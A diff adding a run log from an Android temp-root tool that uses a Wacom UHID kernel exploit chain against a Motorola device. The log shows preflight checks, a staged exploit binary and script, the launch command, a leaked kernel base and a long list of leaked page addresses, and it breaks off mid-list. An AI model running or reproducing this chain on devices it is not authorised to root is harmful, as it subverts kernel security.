@@ -1,0 +1,672 @@
+17:53:09 [*] Shizuku binder connected
+17:53:09 Avr Temp Root 3.0-wacom — LaudaRoot Wacom UHID chain — kernel 6.12.58-android16-6-ga0924fec0959-ab16880834-4k
+17:53:09 [*] One attempt per boot. Keep this app open while the exploit runs (~40-120 s). If it fails or parks: do NOT kill the exploit process; reboot avr before retrying.
+17:53:14 ========== Avr Temp Root 3.0-wacom — LaudaRoot Wacom flow ==========
+17:53:14 device=motorola motorola edge 70 max device=avr board=avr android=17 sdk=37 patch=2026-11-01
+17:53:14 build_display=A171WWH.15-55
+17:53:14 fingerprint=motorola/avr_g/avr:17/A171WWH.15-55/dfb96b-83fbb:user/release-keys
+17:53:14 kernel=6.12.58-android16-6-ga0924fec0959-ab16880834-4k
+17:53:14 uptime=61s pagesize=4096 memAvailable=6801MB
+17:53:14 boot_id=ac004dd2-ba1b-410b-8967-ea5669a9c36c
+17:53:14 boot_guard: stale marker from prior boot — this boot is clear
+17:53:14 [*] KernelSU manager=me.weishu.kernelsu
+17:53:14 --- uid 2000 preflight gates ---
+17:53:14 --- shell identity ---
+17:53:14 uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:shell:s0
+17:53:14 PASS shell_uid_2000
+17:53:14 shell_selinux=u:r:shell:s0
+17:53:14 PASS shell_context
+17:53:14 enforce=1
+17:53:14 PASS selinux_enforcing_before
+17:53:14 --- kernel/device ---
+17:53:14 Linux localhost 6.12.58-android16-6-ga0924fec0959-ab16880834-4k #1 SMP PREEMPT Mon Nov  9 22:02:20 UTC 2026 aarch64 Toybox
+17:53:14 kernel_release=6.12.58-android16-6-ga0924fec0959-ab16880834-4k
+17:53:14 PASS shell_kernel_exact
+17:53:14 PASS arch_aarch64
+17:53:14 uptime=61.80 320.31
+17:53:14 boot_id=ac004dd2-ba1b-410b-8967-ea5669a9c36c
+17:53:14 --- /dev/uhid ---
+17:53:14 crw-rw---- 1 uhid uhid u:object_r:uhid_device:s0  10, 239 1970-03-09 06:11 /dev/uhid
+17:53:14 PASS uhid_open_rdwr
+17:53:14 --- tracefs ---
+17:53:14 PASS tracefs_dir_exists
+17:53:14 PASS tracefs_tracing_on_open_w
+17:53:14 PASS tracefs_trace_marker_open_w
+17:53:14 PASS trace_pipe_raw_cpu6_readable
+17:53:14 filemap_event_id=285
+17:53:14 PASS filemap_event_id_285
+17:53:14 PASS filemap_enable_open_w
+17:53:14 --- /proc/modules ---
+17:53:14 PASS proc_modules_readable
+17:53:14 PASS kernelsu_not_loaded
+17:53:14 --- manager libksud ---
+17:53:14 PASS manager_apk_found
+17:53:14 ksud=/data/app/~~GM5N4AXFbsey_nnbHZBh6Q==/me.weishu.kernelsu-fMMg5QUy6nfjT5aF9yqgYw==/lib/arm64/libksud.so size=5427408
+17:53:14 PASS ksud_executable_found
+17:53:14 PASS ksud_late_load_marker
+17:53:14 --- /data/local/tmp ---
+17:53:14 PASS tmp_dir_writable
+17:53:14 PASS tmp_create_delete
+17:53:14 PASS no_running_exploit_process
+17:53:14 SUMMARY pass=20 fail=0
+17:53:14 [preflight] shell exit rc=0 failLines=0
+17:53:14 [+] preflight gates passed
+17:53:14 [*] staging pinned exp and ksu_stage.sh via Shizuku…
+17:53:14 [+] staged /data/local/tmp/exp size=75880 mode=755 sha256=50e37f3d021ac79f85fdc896f5682b7e3528403f7059793b78de67721ea40104
+17:53:14 [+] staged /data/local/tmp/ksu_stage.sh size=5196 mode=755 sha256=cd46c73353710da45a0a3887cc899d3398669b649603e1456da57d65020f9b34
+17:53:14 [+] exploit assets staged and SHA-256 verified
+17:53:14 [*] cleared stale /data/local/tmp/.zkal and /data/local/tmp/.zkpages
+17:53:14 [*] boot guard recorded for boot_id=ac004dd2-ba1b-410b-8967-ea5669a9c36c — this boot's single attempt is now consumed
+17:53:14 [*] launching /data/local/tmp/exp 6 6 48 2 as uid 2000 (debug=2 -> /data/local/tmp/.zkal)
+17:53:14 [*] keep this app open; NEVER kill the exploit process if it stalls or parks
+17:53:14 [*] exp cpu=6 stage=6 pid=12813 comm=zkex320d
+17:53:14 [*] marker at 36 entry=0x320d00000005 ip=0xffffffd48d86d00c
+17:53:14 [+] kbase=0xffffffd48d300000
+17:53:15 [*] pages leaked: 512/512; kernel range 0xffffff8032767000 .. 0xffffff8a7e82b000
+17:53:15 [*] page 0 kva=0xffffff894af63000
+17:53:15 [*] page 1 kva=0xffffff887729d000
+17:53:15 [*] page 2 kva=0xffffff8862867000
+17:53:15 [*] page 3 kva=0xffffff882a26d000
+17:53:15 [*] page 0 ino=196426 pa=0x9caf63000 kva=0xffffff894af63000
+17:53:15 [*] page 1 ino=196426 pa=0x8f729d000 kva=0xffffff887729d000
+17:53:15 [*] page 2 ino=196426 pa=0x8e2867000 kva=0xffffff8862867000
+17:53:15 [*] page 3 ino=196426 pa=0x8aa26d000 kva=0xffffff882a26d000
+17:53:15 [*] page 4 ino=196426 pa=0x9fd7a3000 kva=0xffffff897d7a3000
+17:53:15 [*] page 5 ino=196426 pa=0x9fd7a6000 kva=0xffffff897d7a6000
+17:53:15 [*] page 6 ino=196426 pa=0x900ab7000 kva=0xffffff8880ab7000
+17:53:15 [*] page 7 ino=196426 pa=0x9fa1bf000 kva=0xffffff897a1bf000
+17:53:15 [*] page 8 ino=196426 pa=0x900a8e000 kva=0xffffff8880a8e000
+17:53:15 [*] page 9 ino=196426 pa=0x8f76e9000 kva=0xffffff88776e9000
+17:53:15 [*] page 10 ino=196426 pa=0x8f76e4000 kva=0xffffff88776e4000
+17:53:15 [*] page 11 ino=196426 pa=0x90035b000 kva=0xffffff888035b000
+17:53:15 [*] page 12 ino=196426 pa=0x9c1efe000 kva=0xffffff8941efe000
+17:53:15 [*] page 13 ino=196426 pa=0x9c4fd9000 kva=0xffffff8944fd9000
+17:53:15 [*] page 14 ino=196426 pa=0x9ce074000 kva=0xffffff894e074000
+17:53:15 [*] page 15 ino=196426 pa=0x9ce071000 kva=0xffffff894e071000
+17:53:15 [*] page 16 ino=196426 pa=0x9748d8000 kva=0xffffff88f48d8000
+17:53:15 [*] page 17 ino=196426 pa=0x976f01000 kva=0xffffff88f6f01000
+17:53:15 [*] page 18 ino=196426 pa=0x9010db000 kva=0xffffff88810db000
+17:53:15 [*] page 19 ino=196426 pa=0x96d64f000 kva=0xffffff88ed64f000
+17:53:15 [*] page 20 ino=196426 pa=0x901e41000 kva=0xffffff8881e41000
+17:53:15 [*] page 21 ino=196426 pa=0x901e44000 kva=0xffffff8881e44000
+17:53:15 [*] page 22 ino=196426 pa=0x96a41b000 kva=0xffffff88ea41b000
+17:53:15 [*] page 23 ino=196426 pa=0x89c2df000 kva=0xffffff881c2df000
+17:53:15 [*] page 24 ino=196426 pa=0x9645c4000 kva=0xffffff88e45c4000
+17:53:15 [*] page 25 ino=196426 pa=0x96c4d3000 kva=0xffffff88ec4d3000
+17:53:15 [*] page 26 ino=196426 pa=0x900708000 kva=0xffffff8880708000
+17:53:15 [*] page 27 ino=196426 pa=0xa6f969000 kva=0xffffff89ef969000
+17:53:15 [*] page 28 ino=196426 pa=0x8dba85000 kva=0xffffff885ba85000
+17:53:15 [*] page 29 ino=196426 pa=0xa6f96a000 kva=0xffffff89ef96a000
+17:53:15 [*] page 30 ino=196426 pa=0x8db1f6000 kva=0xffffff885b1f6000
+17:53:15 [*] page 31 ino=196426 pa=0xa67e21000 kva=0xffffff89e7e21000
+17:53:15 [*] page 32 ino=196426 pa=0x8c744f000 kva=0xffffff884744f000
+17:53:15 [*] page 33 ino=196426 pa=0x9968af000 kva=0xffffff89168af000
+17:53:15 [*] page 34 ino=196426 pa=0x9b8908000 kva=0xffffff8938908000
+17:53:15 [*] page 35 ino=196426 pa=0x88c88f000 kva=0xffffff880c88f000
+17:53:15 [*] page 36 ino=196426 pa=0x976a79000 kva=0xffffff88f6a79000
+17:53:15 [*] page 37 ino=196426 pa=0x955531000 kva=0xffffff88d5531000
+17:53:15 [*] page 38 ino=196426 pa=0x902984000 kva=0xffffff8882984000
+17:53:15 [*] page 39 ino=196426 pa=0x996886000 kva=0xffffff8916886000
+17:53:15 [*] page 40 ino=196426 pa=0x900afc000 kva=0xffffff8880afc000
+17:53:15 [*] page 41 ino=196426 pa=0x996890000 kva=0xffffff8916890000
+17:53:15 [*] page 42 ino=196426 pa=0x9d605e000 kva=0xffffff895605e000
+17:53:15 [*] page 43 ino=196426 pa=0x990a93000 kva=0xffffff8910a93000
+17:53:15 [*] page 44 ino=196426 pa=0x8c6835000 kva=0xffffff8846835000
+17:53:15 [*] page 45 ino=196426 pa=0x96f82e000 kva=0xffffff88ef82e000
+17:53:15 [*] page 46 ino=196426 pa=0x9efb8b000 kva=0xffffff896fb8b000
+17:53:15 [*] page 47 ino=196426 pa=0x9efb87000 kva=0xffffff896fb87000
+17:53:15 [*] page 48 ino=196426 pa=0x96f2ea000 kva=0xffffff88ef2ea000
+17:53:15 [*] page 49 ino=196426 pa=0xa3e484000 kva=0xffffff89be484000
+17:53:15 [*] page 50 ino=196426 pa=0x96f81a000 kva=0xffffff88ef81a000
+17:53:15 [*] page 51 ino=196426 pa=0x99091f000 kva=0xffffff891091f000
+17:53:15 [*] page 52 ino=196426 pa=0x8f73e7000 kva=0xffffff88773e7000
+17:53:15 [*] page 53 ino=196426 pa=0x901a32000 kva=0xffffff8881a32000
+17:53:15 [*] page 54 ino=196426 pa=0x8f73bd000 kva=0xffffff88773bd000
+17:53:15 [*] page 55 ino=196426 pa=0x8db211000 kva=0xffffff885b211000
+17:53:15 [*] page 56 ino=196426 pa=0x9377d0000 kva=0xffffff88b77d0000
+17:53:15 [*] page 57 ino=196426 pa=0x9968ed000 kva=0xffffff89168ed000
+17:53:15 [*] page 58 ino=196426 pa=0x90296c000 kva=0xffffff888296c000
+17:53:15 [*] page 59 ino=196426 pa=0x900570000 kva=0xffffff8880570000
+17:53:15 [*] page 60 ino=196426 pa=0x9377cd000 kva=0xffffff88b77cd000
+17:53:15 [*] page 61 ino=196426 pa=0xa64ebe000 kva=0xffffff89e4ebe000
+17:53:15 [*] page 62 ino=196426 pa=0x96ceeb000 kva=0xffffff88eceeb000
+17:53:15 [*] page 63 ino=196426 pa=0x96f053000 kva=0xffffff88ef053000
+17:53:15 [*] page 64 ino=196426 pa=0xa6f8c4000 kva=0xffffff89ef8c4000
+17:53:15 [*] page 65 ino=196426 pa=0x88f558000 kva=0xffffff880f558000
+17:53:15 [*] page 66 ino=196426 pa=0x8c58e7000 kva=0xffffff88458e7000
+17:53:15 [*] page 67 ino=196426 pa=0x96c495000 kva=0xffffff88ec495000
+17:53:15 [*] page 68 ino=196426 pa=0x8a5441000 kva=0xffffff8825441000
+17:53:15 [*] page 69 ino=196426 pa=0x8df60a000 kva=0xffffff885f60a000
+17:53:15 [*] page 70 ino=196426 pa=0x9be363000 kva=0xffffff893e363000
+17:53:15 [*] page 71 ino=196426 pa=0x9c5796000 kva=0xffffff8945796000
+17:53:15 [*] page 72 ino=196426 pa=0xb2767000 kva=0xffffff8032767000
+17:53:15 [*] page 73 ino=196426 pa=0x96f331000 kva=0xffffff88ef331000
+17:53:15 [*] page 74 ino=196426 pa=0xe030b000 kva=0xffffff806030b000
+17:53:15 [*] page 75 ino=196426 pa=0x8e2950000 kva=0xffffff8862950000
+17:53:15 [*] page 76 ino=196426 pa=0x8a55fe000 kva=0xffffff88255fe000
+17:53:15 [*] page 77 ino=196426 pa=0xa67e86000 kva=0xffffff89e7e86000
+17:53:15 [*] page 78 ino=196426 pa=0x96c4a9000 kva=0xffffff88ec4a9000
+17:53:15 [*] page 79 ino=196426 pa=0x974b36000 kva=0xffffff88f4b36000
+17:53:15 [*] page 80 ino=196426 pa=0x9f3dc7000 kva=0xffffff8973dc7000
+17:53:15 [*] page 81 ino=196426 pa=0x8fb6a1000 kva=0xffffff887b6a1000
+17:53:15 [*] page 82 ino=196426 pa=0xa2a96c000 kva=0xffffff89aa96c000
+17:53:15 [*] page 83 ino=196426 pa=0x8f73e8000 kva=0xffffff88773e8000
+17:53:15 [*] page 84 ino=196426 pa=0x902a04000 kva=0xffffff8882a04000
+17:53:15 [*] page 85 ino=196426 pa=0x9c55b6000 kva=0xffffff89455b6000
+17:53:15 [*] page 86 ino=196426 pa=0x902fd0000 kva=0xffffff8882fd0000
+17:53:15 [*] page 87 ino=196426 pa=0x974858000 kva=0xffffff88f4858000
+17:53:15 [*] page 88 ino=196426 pa=0xd05a1000 kva=0xffffff80505a1000
+17:53:15 [*] page 89 ino=196426 pa=0x902980000 kva=0xffffff8882980000
+17:53:15 [*] page 90 ino=196426 pa=0x8da2b7000 kva=0xffffff885a2b7000
+17:53:15 [*] page 91 ino=196426 pa=0x8d5bbe000 kva=0xffffff8855bbe000
+17:53:15 [*] page 92 ino=196426 pa=0x9c0931000 kva=0xffffff8940931000
+17:53:15 [*] page 93 ino=196426 pa=0x8ccd2e000 kva=0xffffff884cd2e000
+17:53:15 [*] page 94 ino=196426 pa=0x9bec8c000 kva=0xffffff893ec8c000
+17:53:15 [*] page 95 ino=196426 pa=0x9caf5e000 kva=0xffffff894af5e000
+17:53:15 [*] page 96 ino=196426 pa=0x9b7051000 kva=0xffffff8937051000
+17:53:15 [*] page 97 ino=196426 pa=0x9e21a2000 kva=0xffffff89621a2000
+17:53:15 [*] page 98 ino=196426 pa=0x9e0456000 kva=0xffffff8960456000
+17:53:15 [*] page 99 ino=196426 pa=0x9e219d000 kva=0xffffff896219d000
+17:53:15 [*] page 100 ino=196426 pa=0x9e556a000 kva=0xffffff896556a000
+17:53:15 [*] page 101 ino=196426 pa=0x9e4e5e000 kva=0xffffff8964e5e000
+17:53:15 [*] page 102 ino=196426 pa=0x9e22a2000 kva=0xffffff89622a2000
+17:53:15 [*] page 103 ino=196426 pa=0x9e22b2000 kva=0xffffff89622b2000
+17:53:15 [*] page 104 ino=196426 pa=0x9e235a000 kva=0xffffff896235a000
+17:53:15 [*] page 105 ino=196426 pa=0x9b8942000 kva=0xffffff8938942000
+17:53:15 [*] page 106 ino=196426 pa=0x9e4d8a000 kva=0xffffff8964d8a000
+17:53:15 [*] page 107 ino=196426 pa=0x9e4ec2000 kva=0xffffff8964ec2000
+17:53:15 [*] page 108 ino=196426 pa=0x9e4eca000 kva=0xffffff8964eca000
+17:53:15 [*] page 109 ino=196426 pa=0x9e4ed2000 kva=0xffffff8964ed2000
+17:53:15 [*] page 110 ino=196426 pa=0x9e4efb000 kva=0xffffff8964efb000
+17:53:15 [*] page 111 ino=196426 pa=0x9e4edb000 kva=0xffffff8964edb000
+17:53:15 [*] page 112 ino=196426 pa=0x9e4eab000 kva=0xffffff8964eab000
+17:53:15 [*] page 113 ino=196426 pa=0x9d8813000 kva=0xffffff8958813000
+17:53:15 [*] page 114 ino=196426 pa=0x9e4f0b000 kva=0xffffff8964f0b000
+17:53:15 [*] page 115 ino=196426 pa=0x9e04b5000 kva=0xffffff89604b5000
+17:53:15 [*] page 116 ino=196426 pa=0x9e0762000 kva=0xffffff8960762000
+17:53:15 [*] page 117 ino=196426 pa=0x9c5889000 kva=0xffffff8945889000
+17:53:15 [*] page 118 ino=196426 pa=0x96e8f1000 kva=0xffffff88ee8f1000
+17:53:15 [*] page 119 ino=196426 pa=0xa54322000 kva=0xffffff89d4322000
+17:53:15 [*] page 120 ino=196426 pa=0x96e8f2000 kva=0xffffff88ee8f2000
+17:53:15 [*] page 121 ino=196426 pa=0x96e903000 kva=0xffffff88ee903000
+17:53:15 [*] page 122 ino=196426 pa=0x888cba000 kva=0xffffff8808cba000
+17:53:15 [*] page 123 ino=196426 pa=0x9d88db000 kva=0xffffff89588db000
+17:53:15 [*] page 124 ino=196426 pa=0x9d60ba000 kva=0xffffff89560ba000
+17:53:15 [*] page 125 ino=196426 pa=0x9d88bb000 kva=0xffffff89588bb000
+17:53:15 [*] page 126 ino=196426 pa=0x9e0761000 kva=0xffffff8960761000
+17:53:15 [*] page 127 ino=196426 pa=0x9c5872000 kva=0xffffff8945872000
+17:53:15 [*] page 128 ino=196426 pa=0x9c4129000 kva=0xffffff8944129000
+17:53:15 [*] page 129 ino=196426 pa=0x89c2fa000 kva=0xffffff881c2fa000
+17:53:15 [*] page 130 ino=196426 pa=0x9c5059000 kva=0xffffff8945059000
+17:53:15 [*] page 131 ino=196426 pa=0x9fd12c000 kva=0xffffff897d12c000
+17:53:15 [*] page 132 ino=196426 pa=0x88e576000 kva=0xffffff880e576000
+17:53:15 [*] page 133 ino=196426 pa=0x9be182000 kva=0xffffff893e182000
+17:53:15 [*] page 134 ino=196426 pa=0x9be181000 kva=0xffffff893e181000
+17:53:15 [*] page 135 ino=196426 pa=0x9c506b000 kva=0xffffff894506b000
+17:53:15 [*] page 136 ino=196426 pa=0x9fd71c000 kva=0xffffff897d71c000
+17:53:15 [*] page 137 ino=196426 pa=0xa0e7f7000 kva=0xffffff898e7f7000
+17:53:15 [*] page 138 ino=196426 pa=0x9c504b000 kva=0xffffff894504b000
+17:53:15 [*] page 139 ino=196426 pa=0x9701f3000 kva=0xffffff88f01f3000
+17:53:15 [*] page 140 ino=196426 pa=0xa2ecde000 kva=0xffffff89aecde000
+17:53:15 [*] page 141 ino=196426 pa=0x9d04bc000 kva=0xffffff89504bc000
+17:53:15 [*] page 142 ino=196426 pa=0xa5f1df000 kva=0xffffff89df1df000
+17:53:15 [*] page 143 ino=196426 pa=0x96e607000 kva=0xffffff88ee607000
+17:53:15 [*] page 144 ino=196426 pa=0x9c56fd000 kva=0xffffff89456fd000
+17:53:15 [*] page 145 ino=196426 pa=0xa093b0000 kva=0xffffff89893b0000
+17:53:15 [*] page 146 ino=196426 pa=0x96ab06000 kva=0xffffff88eab06000
+17:53:15 [*] page 147 ino=196426 pa=0x95567d000 kva=0xffffff88d567d000
+17:53:15 [*] page 148 ino=196426 pa=0x8c4970000 kva=0xffffff8844970000
+17:53:15 [*] page 149 ino=196426 pa=0x8db8e7000 kva=0xffffff885b8e7000
+17:53:15 [*] page 150 ino=196426 pa=0x96f800000 kva=0xffffff88ef800000
+17:53:15 [*] page 151 ino=196426 pa=0x9fa16b000 kva=0xffffff897a16b000
+17:53:15 [*] page 152 ino=196426 pa=0x9c5131000 kva=0xffffff8945131000
+17:53:15 [*] page 153 ino=196426 pa=0x9c4989000 kva=0xffffff8944989000
+17:53:15 [*] page 154 ino=196426 pa=0x9025df000 kva=0xffffff88825df000
+17:53:15 [*] page 155 ino=196426 pa=0x901e4b000 kva=0xffffff8881e4b000
+17:53:15 [*] page 156 ino=196426 pa=0x9b8da3000 kva=0xffffff8938da3000
+17:53:15 [*] page 157 ino=196426 pa=0x9031b2000 kva=0xffffff88831b2000
+17:53:15 [*] page 158 ino=196426 pa=0x8f7e13000 kva=0xffffff8877e13000
+17:53:15 [*] page 159 ino=196426 pa=0x8c741a000 kva=0xffffff884741a000
+17:53:15 [*] page 160 ino=196426 pa=0x9025f7000 kva=0xffffff88825f7000
+17:53:15 [*] page 161 ino=196426 pa=0xaa547a000 kva=0xffffff8a2547a000
+17:53:15 [*] page 162 ino=196426 pa=0x9efb37000 kva=0xffffff896fb37000
+17:53:15 [*] page 163 ino=196426 pa=0xaa546e000 kva=0xffffff8a2546e000
+17:53:15 [*] page 164 ino=196426 pa=0x96f759000 kva=0xffffff88ef759000
+17:53:15 [*] page 165 ino=196426 pa=0x916e50000 kva=0xffffff8896e50000
+17:53:15 [*] page 166 ino=196426 pa=0x96e169000 kva=0xffffff88ee169000
+17:53:15 [*] page 167 ino=196426 pa=0xa6fb95000 kva=0xffffff89efb95000
+17:53:15 [*] page 168 ino=196426 pa=0xa6fb91000 kva=0xffffff89efb91000
+17:53:15 [*] page 169 ino=196426 pa=0xa6fa75000 kva=0xffffff89efa75000
+17:53:15 [*] page 170 ino=196426 pa=0xa6f8d5000 kva=0xffffff89ef8d5000
+17:53:15 [*] page 171 ino=196426 pa=0x96e118000 kva=0xffffff88ee118000
+17:53:15 [*] page 172 ino=196426 pa=0x96e16c000 kva=0xffffff88ee16c000
+17:53:15 [*] page 173 ino=196426 pa=0x9bf7ed000 kva=0xffffff893f7ed000
+17:53:15 [*] page 174 ino=196426 pa=0x96e0bd000 kva=0xffffff88ee0bd000
+17:53:15 [*] page 175 ino=196426 pa=0x9bf7e9000 kva=0xffffff893f7e9000
+17:53:15 [*] page 176 ino=196426 pa=0x9bf7fc000 kva=0xffffff893f7fc000
+17:53:15 [*] page 177 ino=196426 pa=0x9be16a000 kva=0xffffff893e16a000
+17:53:15 [*] page 178 ino=196426 pa=0x9fa115000 kva=0xffffff897a115000
+17:53:15 [*] page 179 ino=196426 pa=0x8db1c8000 kva=0xffffff885b1c8000
+17:53:15 [*] page 180 ino=196426 pa=0x96f204000 kva=0xffffff88ef204000
+17:53:15 [*] page 181 ino=196426 pa=0x9f3dac000 kva=0xffffff8973dac000
+17:53:15 [*] page 182 ino=196426 pa=0x8f7428000 kva=0xffffff8877428000
+17:53:15 [*] page 183 ino=196426 pa=0x9014c2000 kva=0xffffff88814c2000
+17:53:15 [*] page 184 ino=196426 pa=0x9014bf000 kva=0xffffff88814bf000
+17:53:15 [*] page 185 ino=196426 pa=0xd074c000 kva=0xffffff805074c000
+17:53:15 [*] page 186 ino=196426 pa=0xc487b000 kva=0xffffff804487b000
+17:53:15 [*] page 187 ino=196426 pa=0xd2830000 kva=0xffffff8052830000
+17:53:15 [*] page 188 ino=196426 pa=0xc384e000 kva=0xffffff804384e000
+17:53:15 [*] page 189 ino=196426 pa=0x95a78a000 kva=0xffffff88da78a000
+17:53:15 [*] page 190 ino=196426 pa=0x960812000 kva=0xffffff88e0812000
+17:53:15 [*] page 191 ino=196426 pa=0x9013c0000 kva=0xffffff88813c0000
+17:53:15 [*] page 192 ino=196426 pa=0x96d35e000 kva=0xffffff88ed35e000
+17:53:15 [*] page 193 ino=196426 pa=0x91852c000 kva=0xffffff889852c000
+17:53:15 [*] page 194 ino=196426 pa=0xa2adbd000 kva=0xffffff89aadbd000
+17:53:15 [*] page 195 ino=196426 pa=0x9b898c000 kva=0xffffff893898c000
+17:53:15 [*] page 196 ino=196426 pa=0x9f4ee1000 kva=0xffffff8974ee1000
+17:53:15 [*] page 197 ino=196426 pa=0x9f4cf9000 kva=0xffffff8974cf9000
+17:53:15 [*] page 198 ino=196426 pa=0x94d905000 kva=0xffffff88cd905000
+17:53:15 [*] page 199 ino=196426 pa=0xc4bc3000 kva=0xffffff8044bc3000
+17:53:15 [*] page 200 ino=196426 pa=0xa13868000 kva=0xffffff8993868000
+17:53:15 [*] page 201 ino=196426 pa=0x96082e000 kva=0xffffff88e082e000
+17:53:15 [*] page 202 ino=196426 pa=0x9c4a93000 kva=0xffffff8944a93000
+17:53:15 [*] page 203 ino=196426 pa=0x9f271e000 kva=0xffffff897271e000
+17:53:15 [*] page 204 ino=196426 pa=0x9c5910000 kva=0xffffff8945910000
+17:53:15 [*] page 205 ino=196426 pa=0x9d6067000 kva=0xffffff8956067000
+17:53:15 [*] page 206 ino=196426 pa=0x95a71e000 kva=0xffffff88da71e000
+17:53:15 [*] page 207 ino=196426 pa=0x933c26000 kva=0xffffff88b3c26000
+17:53:15 [*] page 208 ino=196426 pa=0x8c4366000 kva=0xffffff8844366000
+17:53:15 [*] page 209 ino=196426 pa=0x96d321000 kva=0xffffff88ed321000
+17:53:15 [*] page 210 ino=196426 pa=0x974833000 kva=0xffffff88f4833000
+17:53:15 [*] page 211 ino=196426 pa=0x970b53000 kva=0xffffff88f0b53000
+17:53:15 [*] page 212 ino=196426 pa=0x9429dd000 kva=0xffffff88c29dd000
+17:53:15 [*] page 213 ino=196426 pa=0xa6fbdf000 kva=0xffffff89efbdf000
+17:53:15 [*] page 214 ino=196426 pa=0xca9fe000 kva=0xffffff804a9fe000
+17:53:15 [*] page 215 ino=196426 pa=0x96b171000 kva=0xffffff88eb171000
+17:53:15 [*] page 216 ino=196426 pa=0x96b174000 kva=0xffffff88eb174000
+17:53:15 [*] page 217 ino=196426 pa=0x96b085000 kva=0xffffff88eb085000
+17:53:15 [*] page 218 ino=196426 pa=0x8d0499000 kva=0xffffff8850499000
+17:53:15 [*] page 219 ino=196426 pa=0x976ca1000 kva=0xffffff88f6ca1000
+17:53:15 [*] page 220 ino=196426 pa=0xe1820000 kva=0xffffff8061820000
+17:53:15 [*] page 221 ino=196426 pa=0x9ce2e7000 kva=0xffffff894e2e7000
+17:53:15 [*] page 222 ino=196426 pa=0x89fdb3000 kva=0xffffff881fdb3000
+17:53:15 [*] page 223 ino=196426 pa=0x8aa0e8000 kva=0xffffff882a0e8000
+17:53:15 [*] page 224 ino=196426 pa=0x9e4e83000 kva=0xffffff8964e83000
+17:53:15 [*] page 225 ino=196426 pa=0x974b25000 kva=0xffffff88f4b25000
+17:53:15 [*] page 226 ino=196426 pa=0x955417000 kva=0xffffff88d5417000
+17:53:15 [*] page 227 ino=196426 pa=0x95a5e2000 kva=0xffffff88da5e2000
+17:53:15 [*] page 228 ino=196426 pa=0x901369000 kva=0xffffff8881369000
+17:53:15 [*] page 229 ino=196426 pa=0x90136a000 kva=0xffffff888136a000
+17:53:15 [*] page 230 ino=196426 pa=0xa6f9f3000 kva=0xffffff89ef9f3000
+17:53:15 [*] page 231 ino=196426 pa=0x96f305000 kva=0xffffff88ef305000
+17:53:15 [*] page 232 ino=196426 pa=0x9cae48000 kva=0xffffff894ae48000
+17:53:15 [*] page 233 ino=196426 pa=0x9cae52000 kva=0xffffff894ae52000
+17:53:15 [*] page 234 ino=196426 pa=0x9cadcf000 kva=0xffffff894adcf000
+17:53:15 [*] page 235 ino=196426 pa=0x9d6043000 kva=0xffffff8956043000
+17:53:15 [*] page 236 ino=196426 pa=0x9ce04d000 kva=0xffffff894e04d000
+17:53:15 [*] page 237 ino=196426 pa=0x9ce2cf000 kva=0xffffff894e2cf000
+17:53:15 [*] page 238 ino=196426 pa=0xc0b9b000 kva=0xffffff8040b9b000
+17:53:15 [*] page 239 ino=196426 pa=0xa2ed91000 kva=0xffffff89aed91000
+17:53:15 [*] page 240 ino=196426 pa=0x9fd4af000 kva=0xffffff897d4af000
+17:53:15 [*] page 241 ino=196426 pa=0xa187b3000 kva=0xffffff89987b3000
+17:53:15 [*] page 242 ino=196426 pa=0x9fd4bd000 kva=0xffffff897d4bd000
+17:53:15 [*] page 243 ino=196426 pa=0xa187a7000 kva=0xffffff89987a7000
+17:53:15 [*] page 244 ino=196426 pa=0xa23c4d000 kva=0xffffff89a3c4d000
+17:53:15 [*] page 245 ino=196426 pa=0xaa5670000 kva=0xffffff8a25670000
+17:53:15 [*] page 246 ino=196426 pa=0xaa2bb0000 kva=0xffffff8a22bb0000
+17:53:15 [*] page 247 ino=196426 pa=0xaa5673000 kva=0xffffff8a25673000
+17:53:15 [*] page 248 ino=196426 pa=0xa3c3a0000 kva=0xffffff89bc3a0000
+17:53:15 [*] page 249 ino=196426 pa=0xa049b6000 kva=0xffffff89849b6000
+17:53:15 [*] page 250 ino=196426 pa=0xa3c3a2000 kva=0xffffff89bc3a2000
+17:53:15 [*] page 251 ino=196426 pa=0xa3c32b000 kva=0xffffff89bc32b000
+17:53:15 [*] page 252 ino=196426 pa=0x9fd591000 kva=0xffffff897d591000
+17:53:15 [*] page 253 ino=196426 pa=0xaa5794000 kva=0xffffff8a25794000
+17:53:15 [*] page 254 ino=196426 pa=0x96c601000 kva=0xffffff88ec601000
+17:53:15 [*] page 255 ino=196426 pa=0x94117a000 kva=0xffffff88c117a000
+17:53:15 [*] page 256 ino=196426 pa=0x976e8e000 kva=0xffffff88f6e8e000
+17:53:15 [*] page 257 ino=196426 pa=0x95a4f9000 kva=0xffffff88da4f9000
+17:53:15 [*] page 258 ino=196426 pa=0xa5208b000 kva=0xffffff89d208b000
+17:53:15 [*] page 259 ino=196426 pa=0x970151000 kva=0xffffff88f0151000
+17:53:15 [*] page 260 ino=196426 pa=0xaa562b000 kva=0xffffff8a2562b000
+17:53:15 [*] page 261 ino=196426 pa=0x90040d000 kva=0xffffff888040d000
+17:53:15 [*] page 262 ino=196426 pa=0xaa5629000 kva=0xffffff8a25629000
+17:53:15 [*] page 263 ino=196426 pa=0x970161000 kva=0xffffff88f0161000
+17:53:15 [*] page 264 ino=196426 pa=0x9185ef000 kva=0xffffff88985ef000
+17:53:15 [*] page 265 ino=196426 pa=0x8db456000 kva=0xffffff885b456000
+17:53:15 [*] page 266 ino=196426 pa=0x94108c000 kva=0xffffff88c108c000
+17:53:15 [*] page 267 ino=196426 pa=0xa3c39f000 kva=0xffffff89bc39f000
+17:53:15 [*] page 268 ino=196426 pa=0x933694000 kva=0xffffff88b3694000
+17:53:15 [*] page 269 ino=196426 pa=0x8cccfe000 kva=0xffffff884ccfe000
+17:53:15 [*] page 270 ino=196426 pa=0xa23c2d000 kva=0xffffff89a3c2d000
+17:53:15 [*] page 271 ino=196426 pa=0x9c1e17000 kva=0xffffff8941e17000
+17:53:15 [*] page 272 ino=196426 pa=0xa2abe9000 kva=0xffffff89aabe9000
+17:53:15 [*] page 273 ino=196426 pa=0x8a1725000 kva=0xffffff8821725000
+17:53:15 [*] page 274 ino=196426 pa=0x990bbe000 kva=0xffffff8910bbe000
+17:53:15 [*] page 275 ino=196426 pa=0x90281c000 kva=0xffffff888281c000
+17:53:15 [*] page 276 ino=196426 pa=0x890a6e000 kva=0xffffff8810a6e000
+17:53:15 [*] page 277 ino=196426 pa=0x9fa2b6000 kva=0xffffff897a2b6000
